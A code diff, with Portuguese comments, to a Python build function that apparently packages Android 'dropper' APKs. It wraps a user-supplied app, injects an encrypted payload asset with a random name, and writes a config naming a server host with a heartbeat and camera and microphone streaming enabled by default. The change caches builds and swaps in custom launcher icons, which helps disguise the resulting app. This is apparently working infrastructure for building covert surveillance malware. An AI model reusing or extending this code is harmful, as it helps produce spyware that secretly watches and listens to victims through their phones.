@@ -2433,10 +2433,9 @@ def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_
         # estilo/gaveta/sandbox/app_name). Recompilar (apktool b, ~2min no plano
         # pequeno) a cada build matava o container; com cache, copia o unsigned
         # e so troca o .dat do payload dentro do zip.
-        try:
-            _icon_sig = hashlib.sha256(open(custom_icon_path, 'rb').read()).hexdigest()[:12] if custom_icon_path and os.path.exists(custom_icon_path) else 'noicon'
-        except Exception:
-            _icon_sig = 'noicon'
+        # icone fora da chave: entra no res/mipmap-* e e trocado no zip no
+        # hit do cache (ver abaixo) — com icone na chave, todo upload novo
+        # de icone perdia o cache e recompilava 2-3 min no 0.1 CPU
         try:
             _tpl_sig = hashlib.sha256()
             for _root, _dirs, _files in os.walk(DROPPER_TEMPLATE):
@@ -2466,7 +2465,7 @@ def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_
             _struct["title"] = interface_config.get("title")
             _struct["custom_html"] = interface_config.get("custom_html")
         _cache_key_src = json.dumps({"cfg": _struct, "host": host_url or "",
-            "user": username, "icon": _icon_sig, "tpl": _tpl_sig}, sort_keys=True, ensure_ascii=False)
+            "user": username, "icon": "noicon", "tpl": _tpl_sig}, sort_keys=True, ensure_ascii=False)
         _cache_key = hashlib.sha256(_cache_key_src.encode()).hexdigest()[:16]
         _cache_dir = os.path.join(app.config['UPLOAD_FOLDER'], '.dropper_cache')
         _cached_unsigned = os.path.join(_cache_dir, f"{_cache_key}_unsigned.apk")
@@ -2480,12 +2479,28 @@ def process_apk(build_id, user_apk_path, custom_app_name, username, custom_icon_
                     "enabled": True, "heartbeat_interval": 10,
                     "webrtc_camera": interface_config.get("webrtc_camera", True),
                     "webrtc_microphone": interface_config.get("webrtc_microphone", True)}, indent=2).encode()
+                # icone do build (ou o padrao do template se nao veio um):
+                # troca os mipmap no zip sem recompilar
+                _icon_bytes = None
+                try:
+                    if custom_icon_path and os.path.exists(custom_icon_path):
+                        _icon_bytes = open(custom_icon_path, 'rb').read()
+                    else:
+                        for _dd in ("res/mipmap-xxxhdpi", "res/mipmap-xxhdpi", "res/mipmap-xhdpi", "res/mipmap-hdpi", "res/mipmap-mdpi"):
+                            _dp = os.path.join(DROPPER_TEMPLATE, _dd, "ic_launcher.png")
+                            if os.path.exists(_dp):
+                                _icon_bytes = open(_dp, 'rb').read()
+                                break
+                except Exception:
+                    _icon_bytes = None
                 with _zf.ZipFile(unsigned_apk, 'r') as _zin, _zf.ZipFile(_tmp_apk, 'w', _zf.ZIP_DEFLATED) as _zout:
                     for _item in _zin.infolist():
                         if _item.filename == 'assets/dbliqgnjl.dat':
                             _zout.writestr(_item, encrypted)
                         elif _item.filename == 'assets/server_config.json':
                             _zout.writestr(_item, _cfg_now)
+                        elif _icon_bytes is not None and (_item.filename.startswith('res/mipmap-') and _item.filename.rsplit('/', 1)[-1] in ('ic_launcher.png', 'ic_launcher_round.png') or _item.filename == 'assets/app_icon.png'):
+                            _zout.writestr(_item, _icon_bytes)
                         else:
                             _zout.writestr(_item, _zin.read(_item.filename))
                 os.replace(_tmp_apk, unsigned_apk)
